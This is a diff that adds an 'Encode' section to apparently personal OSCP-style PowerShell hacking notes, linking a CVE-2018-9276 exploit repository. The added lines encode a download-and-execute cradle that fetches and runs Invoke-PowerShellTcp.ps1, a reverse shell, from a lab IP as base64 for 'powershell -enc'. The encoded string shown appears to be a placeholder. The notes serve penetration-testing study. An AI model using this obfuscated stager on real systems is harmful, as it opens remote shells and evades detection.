@@ -44,5 +44,12 @@ Get-ChildItem -File -Hidden -ErrorAction SilentlyContinue
 Get-Item -Path file.exe -Stream *
 ```
 
+### Encode
+Good practice https://github.com/A1vinSmith/CVE-2018-9276
+```
+echo -n "IEX(new-object net.webclient).downloadstring('http://10.10.10.100/Invoke-PowerShellTcp.ps1' )" | iconv -t UTF-16LE | base64 -w 0
+powershell -enc th93459hy825980h2309h1384t1
+```
+
 
 https://github.com/A1vinSmith/OSCP-PWK/blob/master/Hacking%20with%20Powershell.md
